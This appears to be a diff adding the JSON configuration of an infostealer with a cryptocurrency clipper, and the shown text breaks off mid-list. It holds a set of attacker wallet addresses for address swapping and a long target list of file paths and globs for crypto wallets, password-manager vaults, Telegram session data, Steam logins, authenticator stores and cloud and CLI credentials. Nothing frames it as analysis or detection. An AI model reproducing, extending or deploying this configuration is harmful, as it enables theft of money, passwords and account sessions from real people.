@@ -1,0 +1,5363 @@
+{
+ "header_hex": "8de4e5e4b4b7b0b0e0b0e5b7e45a2781",
+ "flags": [
+  129,
+  1,
+  1,
+  1,
+  0,
+  1,
+  1,
+  1
+ ],
+ "clipper": {
+  "BTC": "bc1qk8g89a63nnu0yv2r7z8qt7vwvgz8l8wka2tpnf",
+  "ETH": "0xE7Fd1e1Ae478eB2835Fa22457D9778678AF678ef",
+  "TRX": "TKLJrCwcnBqrH6B1sQ8YUaEfoY8UwKCLD6",
+  "XMR": "4AGw2pX6rohbdU2kYaDkQp3MrX4nciuRFJfRTqyzwvPLdMhppRL5Jws6w7iVDnkKCET52ysPmTBzfhJ11ztJijfJMQAFMMB",
+  "SOL": "CkPT8wStSfeZyAiDB9xgXQTHDorUXFaHX1qAJDqPuW3t",
+  "TON": "UQBV1xoybFKJH78aRMDS9X5WtBUutU-h89CQwv3QgCK7vGml",
+  "LTC": "ltc1qmffzuwklqau9kw8pzpakq6fckt5u0gjnm6xz40",
+  "XRP": "rBeMtZbkYfHAsXmjHHMVWfc1nXMbwCoR19",
+  "ADA": "addr1q8znd6q98fs5zqm2v6ywahmltfse9w2lv5ladthm4je47ln62yx3pw2n755cfl3fncjk0gjge8v8k0hut7kdkkte9s9srmc674",
+  "BCH": "qpc9nvgmgtu3sht2ym52e7llk8v6rf48ls6kr473ep"
+ },
+ "targets": [
+  {
+   "name": "Anoncoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Anoncoin",
+     "globs": [
+      "*wal*dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "IOcoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\IOcoin",
+     "globs": [
+      "*wal*dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Heroku CLI",
+   "rules": [
+    {
+     "path": "%USERPROFILE%",
+     "globs": [
+      ".netrc",
+      "_netrc"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Notesnook",
+   "rules": [
+    {
+     "path": "%APPDATA%\\notesnook",
+     "globs": [
+      "*.json",
+      "*.sqlite*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Syscoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Syscoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "KeePassXC (config)",
+   "rules": [
+    {
+     "path": "%APPDATA%\\KeePassXC",
+     "globs": [
+      "*.ini",
+      "keepassxc.ini"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Qtum Electrum",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Electrum-QTUM\\wallets",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Roblox Studio",
+   "rules": [
+    {
+     "path": "%LOCALAPPDATA%\\Roblox",
+     "globs": [
+      "GlobalBasicSettings.xml",
+      "*.json"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Bookmap",
+   "rules": [
+    {
+     "path": "C:\\Bookmap\\Data",
+     "globs": [
+      "*.cfg",
+      "*.xml",
+      "*.json"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Stablecoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Stablecoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "YACoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\YACoin",
+     "globs": [
+      "*wal*dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Daedalus Testnet",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Daedalus Testnet",
+     "globs": [
+      "she*sqlite"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "MultiDoge",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\.multidoge",
+     "globs": [
+      "*.wallet",
+      "*.wallet.backup"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\MultiDoge",
+     "globs": [
+      "multidoge.wallet"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Miota",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Miota",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Bisq",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Bisq\\wallet",
+     "globs": [
+      "*.wallet",
+      "*.spvchain"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Mega",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Mega Limited",
+     "globs": [
+      "*.json",
+      "*.cfg"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Yandex Disk",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Yandex\\Yandex.Disk",
+     "globs": [
+      "*.cfg",
+      "*.ini"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "ownCloud",
+   "rules": [
+    {
+     "path": "%APPDATA%\\ownCloud",
+     "globs": [
+      "cookies.db",
+      "*.cfg"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Electrum-GRS",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Electrum-GRS",
+     "globs": [
+      "default_wallet"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Box Drive",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Box",
+     "globs": [
+      "*.db",
+      "*.json"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "NinjaTrader",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\Documents\\NinjaTrader 8",
+     "globs": [
+      "*.xml"
+     ]
+    },
+    {
+     "path": "%USERPROFILE%\\Documents\\NinjaTrader 7",
+     "globs": [
+      "*.xml"
+     ]
+    }
+   ],
+   "category": 3,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Americoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Americoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Authy Desktop",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Authy Desktop\\Local Storage\\leveldb",
+     "globs": [
+      "*.log",
+      "*.ldb"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Authy Desktop",
+     "globs": [
+      "Cookies",
+      "Network Persistent State",
+      "Local State"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Tron",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Tron",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Discord PTB",
+   "rules": [
+    {
+     "path": "%APPDATA%\\discordptb",
+     "globs": []
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": [
+    "discord"
+   ]
+  },
+  {
+   "name": "Electrum-rvn",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Electrum-rvn",
+     "globs": [
+      "default_wallet"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Joplin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Joplin",
+     "globs": [
+      "*.sqlite*",
+      "settings.json",
+      "info.json"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Phoenixcoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Phoenixcoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Bitcoin Core",
+   "rules": [
+    {
+     "path": "%LOCALAPPDATA%\\Bitcoin\\wallets",
+     "globs": [
+      "*"
+     ]
+    },
+    {
+     "path": "%LOCALAPPDATA%\\Bitcoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Bitcoin\\wallets",
+     "globs": [
+      "*"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Bitcoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "aeternity BaseÆpp",
+   "rules": [
+    {
+     "path": "%APPDATA%\\aepp-base",
+     "globs": [
+      "*.keystore",
+      "*.json"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Claude Desktop",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Claude\\Local Storage\\leveldb",
+     "globs": [
+      "*.log",
+      "*.ldb"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Claude",
+     "globs": [
+      "*.json",
+      "Cookies",
+      "Local State"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Ronin Wallet Desktop",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Ronin Wallet",
+     "globs": [
+      "Local State",
+      "*.json"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Ronin Wallet\\Local Storage\\leveldb",
+     "globs": [
+      "*.log",
+      "*.ldb"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "MyCrypto",
+   "rules": [
+    {
+     "path": "%APPDATA%\\MyCrypto",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Coinomi",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Coinomi\\wallets",
+     "globs": [
+      "*"
+     ]
+    },
+    {
+     "path": "%LOCALAPPDATA%\\Coinomi\\Coinomi",
+     "globs": [
+      "*.config",
+      "*.wallet"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Stellar",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Stellar",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Emercoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Emercoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Craft",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Craft",
+     "globs": [
+      "Cookies",
+      "Local State",
+      "*.db",
+      "*.json"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Forkgram",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Forkgram\\tdata",
+     "globs": [
+      "dto",
+      "key_data",
+      "settingss",
+      "key_datas",
+      "map*",
+      "prefix",
+      "D????????????????",
+      "usertag",
+      "info"
+     ]
+    }
+   ],
+   "category": 6,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Password Boss",
+   "rules": [
+    {
+     "path": "%LOCALAPPDATA%\\Password Boss",
+     "globs": [
+      "*.db"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "cTrader",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\Documents\\cTrader",
+     "globs": [
+      "*.xml",
+      "*.json"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Spotware\\cTrader",
+     "globs": [
+      "*.json",
+      "*.xml"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Junkoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Junkoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Viacoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Viacoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Bybit Desktop",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Bybit\\Local Storage\\leveldb",
+     "globs": [
+      "*.ldb",
+      "*.log"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Bybit",
+     "globs": [
+      "Cookies",
+      "Local State",
+      "*.json"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Sticky Password",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Sticky Password",
+     "globs": [
+      "*.spc",
+      "*.db3"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "HeidiSQL (portable)",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\.heidisql",
+     "globs": [
+      "portable_settings.txt"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "BitBox",
+   "rules": [
+    {
+     "path": "%APPDATA%\\BitBox",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "ThinkOrSwim",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\.thinkorswim",
+     "globs": [
+      "*.props",
+      "*.xml"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "MetaTrader",
+   "rules": [
+    {
+     "path": "%APPDATA%\\MetaQuotes\\Terminal",
+     "globs": [
+      "credentials.dat",
+      "accounts.ini",
+      "*.ini",
+      "*.dat"
+     ]
+    }
+   ],
+   "category": 4,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Electrum-VTC",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Electrum-VTC",
+     "globs": [
+      "default_wallet"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Evernote Legacy",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Evernote",
+     "globs": [
+      "preferences.xml",
+      "accounts.xml",
+      "*.exb"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "KeepKey",
+   "rules": [
+    {
+     "path": "%APPDATA%\\KeepKey",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Kotatogram",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Kotatogram Desktop\\tdata",
+     "globs": [
+      "dto",
+      "usertag",
+      "settingss",
+      "key_datas",
+      "D????????????????",
+      "prefix",
+      "key_data",
+      "map*",
+      "info"
+     ]
+    }
+   ],
+   "category": 6,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Myki",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Myki",
+     "globs": [
+      "*.json",
+      "*.db"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Exodus",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Exodus",
+     "globs": [
+      "passphrase.json",
+      "exodus.conf.json",
+      "window-state.json",
+      "info.seco",
+      "seed.seco"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Windsurf",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Windsurf\\Local Storage\\leveldb",
+     "globs": [
+      "*.log",
+      "*.ldb"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Windsurf",
+     "globs": [
+      "Cookies",
+      "Local State",
+      "*.json"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Simplenote",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Simplenote",
+     "globs": [
+      "*.json"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Worldcoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Worldcoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Backblaze B2",
+   "rules": [
+    {
+     "path": "%USERPROFILE%",
+     "globs": [
+      ".b2_account_info"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "OneDrive",
+   "rules": [
+    {
+     "path": "%LOCALAPPDATA%\\Microsoft\\OneDrive\\settings",
+     "globs": [
+      "*.dat",
+      "*.ini"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Telegram Portable",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\Documents\\Telegram Desktop\\tdata",
+     "globs": [
+      "key_data",
+      "info",
+      "usertag",
+      "D????????????????",
+      "settingss",
+      "key_datas",
+      "prefix",
+      "map*",
+      "dto"
+     ]
+    }
+   ],
+   "category": 6,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Terraform",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\.terraform.d",
+     "globs": [
+      "credentials.tfrc.json",
+      "terraform.rc"
+     ]
+    },
+    {
+     "path": "%APPDATA%",
+     "globs": [
+      "credentials.tfrc.json",
+      "terraform.rc"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Peercoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Peercoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Scaleway CLI",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\.config\\scw",
+     "globs": [
+      "config.yaml"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "haven",
+   "rules": [
+    {
+     "path": "%APPDATA%\\haven",
+     "globs": [
+      "*.keys"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "1Password",
+   "rules": [
+    {
+     "path": "%LOCALAPPDATA%\\1Password",
+     "globs": [
+      "*.sqlite*"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\1Password",
+     "globs": [
+      "*.sqlite*"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Zen",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Zen",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "RoboForm (portable)",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\Documents\\My RoboForm Data",
+     "globs": [
+      "*.ruf",
+      "*.rfp"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Electrum-XVG",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Electrum-XVG",
+     "globs": [
+      "default_wallet"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "devcoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\devcoin",
+     "globs": [
+      "*wal*dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Bitwarden",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Bitwarden",
+     "globs": [
+      "data.json"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Sumokoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Sumokoin",
+     "globs": [
+      "*.keys"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "MultiBitHD",
+   "rules": [
+    {
+     "path": "%APPDATA%\\MultiBitHD",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "BlueWallet",
+   "rules": [
+    {
+     "path": "%APPDATA%\\BlueWallet",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "RedisInsight",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Redis Insight",
+     "globs": [
+      "config.json",
+      "*.sqlite*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Supabase CLI",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\.supabase",
+     "globs": [
+      "*.toml",
+      "access-token"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Jaxx",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Jaxx Liberty\\Local Storage\\leveldb",
+     "globs": [
+      "*.ldb",
+      "*.log"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Jaxx Liberty",
+     "globs": [
+      "Local State",
+      "*.json"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\com.liberty.jaxx",
+     "globs": [
+      "**"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "MultiCharts",
+   "rules": [
+    {
+     "path": "%APPDATA%\\MultiCharts",
+     "globs": [
+      "*.ini",
+      "*.cfg",
+      "*.xml"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Focalboard",
+   "rules": [
+    {
+     "path": "%APPDATA%\\focalboard",
+     "globs": [
+      "*.json"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Mincoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Mincoin",
+     "globs": [
+      "*wal*dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Steam",
+   "rules": [
+    {
+     "path": "%reg:HKCU\\Software\\Valve\\Steam:SteamPath%",
+     "globs": [
+      "ssfn*",
+      "loginusers.vdf"
+     ]
+    },
+    {
+     "path": "%reg:HKCU\\Software\\Valve\\Steam:SteamPath%\\config",
+     "globs": [
+      "*.vdf"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": [
+    "steam"
+   ]
+  },
+  {
+   "name": "TokenPocket",
+   "rules": [
+    {
+     "path": "%APPDATA%\\TokenPocket",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "pgAdmin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\pgAdmin",
+     "globs": [
+      "*.sqlite*",
+      "servers.json",
+      "pgadmin4.db"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Grass",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Grass",
+     "globs": [
+      "Network Persistent State",
+      "Preferences",
+      "*.sqlite*",
+      "LOCK",
+      "*.log",
+      "*.ldb",
+      "*.json",
+      "*.db",
+      "Local State",
+      "LOG*",
+      "Cookies",
+      "CURRENT",
+      "MANIFEST-*"
+     ]
+    }
+   ],
+   "category": 3,
+   "label": "",
+   "list_b": [],
+   "list_c": [
+    "grass"
+   ]
+  },
+  {
+   "name": "Padloc",
+   "rules": [
+    {
+     "path": "%APPDATA%\\padloc",
+     "globs": [
+      "*.db",
+      "*.json"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Notezilla",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Conceptworld\\Notezilla",
+     "globs": [
+      "Notes*.db"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Specter",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Specter",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Rabby Wallet",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Rabby",
+     "globs": [
+      "Local State",
+      "Cookies",
+      "Network Persistent State"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Rabby\\Local Storage\\leveldb",
+     "globs": [
+      "*.log",
+      "*.ldb"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Binance",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Binance",
+     "globs": [
+      ".finger-print.fp",
+      "app-store.json",
+      "window-state.json",
+      "simple-storage.json"
+     ]
+    }
+   ],
+   "category": 1,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Fastcoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Fastcoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Electrum-BTCP",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Electrum-BTCP",
+     "globs": [
+      "default_wallet"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Electrum-MYR",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Electrum-MYR",
+     "globs": [
+      "default_wallet"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "pCloud Drive",
+   "rules": [
+    {
+     "path": "%APPDATA%\\pCloud",
+     "globs": [
+      "*.cfg",
+      "*.db"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Navicat",
+   "rules": [
+    {
+     "path": "%APPDATA%\\PremiumSoft\\Navicat",
+     "globs": [
+      "*.reg",
+      "servers.cfg"
+     ]
+    }
+   ],
+   "category": 3,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Riot Client",
+   "rules": [
+    {
+     "path": "%LOCALAPPDATA%\\Riot Games\\Riot Client\\Config",
+     "globs": [
+      "*.json",
+      "*.yaml"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Pulumi",
+   "rules": [
+    {
+     "path": "%USERPROFILE%\\.pulumi",
+     "globs": [
+      "stacks.json",
+      "credentials.json"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Boostnote",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Boostnote",
+     "globs": [
+      "boostnote.json"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "OneNote (cached)",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Microsoft\\OneNote",
+     "globs": [
+      "*.xml",
+      "Settings.xml"
+     ]
+    },
+    {
+     "path": "%LOCALAPPDATA%\\Microsoft\\OneNote",
+     "globs": [
+      "*.bin"
+     ]
+    }
+   ],
